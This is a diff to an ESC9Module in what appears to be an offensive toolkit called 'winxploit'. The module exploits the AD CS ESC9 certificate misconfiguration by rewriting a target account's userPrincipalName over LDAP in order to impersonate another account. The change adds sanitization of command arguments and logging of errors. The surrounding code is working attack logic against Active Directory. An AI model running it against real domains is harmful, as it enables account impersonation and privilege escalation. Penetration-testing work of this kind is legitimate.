@@ -42,6 +42,7 @@ relies on weaker mechanisms (UPN or DNS name), enabling impersonation.
 from __future__ import annotations
 
 import contextlib
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -61,6 +62,9 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 
 class ESC9Module(BaseModule):
@@ -379,18 +383,26 @@ class ESC9Module(BaseModule):
         self, session: Any, account: str, upn: str, domain: str, dc: str,
     ) -> bool:
         """Set the userPrincipalName attribute on an account."""
-        base_dn = ",".join(f"DC={p}" for p in domain.split("."))
+        # Sanitize all user-controlled inputs to prevent command injection
+        s_dc = sanitize_command_arg(dc)
+        s_domain = sanitize_command_arg(domain)
+        s_username = sanitize_command_arg(self.get_option("USERNAME"))
+        s_password = sanitize_command_arg(self.get_option("PASSWORD") or "")
+        s_account = sanitize_command_arg(account)
+        s_upn = sanitize_command_arg(upn)
+
+        base_dn = ",".join(f"DC={p}" for p in s_domain.split("."))
         cmd = (
             f"python3 -c \""
             f"import ldap3; "
-            f"s = ldap3.Server('{dc}', get_info=ldap3.ALL); "
-            f"c = ldap3.Connection(s, user='{domain}\\\\{self.get_option('USERNAME')}', "
-            f"password='{self.get_option('PASSWORD') or ''}', auto_bind=True); "
-            f"c.search('{base_dn}', '(sAMAccountName={account})', "
+            f"s = ldap3.Server('{s_dc}', get_info=ldap3.ALL); "
+            f"c = ldap3.Connection(s, user='{s_domain}\\\\{s_username}', "
+            f"password='{s_password}', auto_bind=True); "
+            f"c.search('{base_dn}', '(sAMAccountName={s_account})', "
             f"attributes=['distinguishedName']); "
             f"dn = str(c.entries[0].entry_dn) if c.entries else ''; "
             f"print(dn); "
-            f"c.modify(dn, {{'userPrincipalName': [(ldap3.MODIFY_REPLACE, ['{upn}'])]}}) "
+            f"c.modify(dn, {{'userPrincipalName': [(ldap3.MODIFY_REPLACE, ['{s_upn}'])]}}) "
             f"if dn else None; "
             f"print('OK' if c.result['result'] == 0 else 'FAIL')"
             f"\""
@@ -399,7 +411,8 @@ class ESC9Module(BaseModule):
             result = await session.execute(cmd)
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
             return "OK" in stdout
-        except Exception:
+        except Exception as exc:
+            logger.error("Failed to set UPN on %s: %s", account, exc)
             return False
 
     def _build_wrapper(self) -> CertipyWrapper:
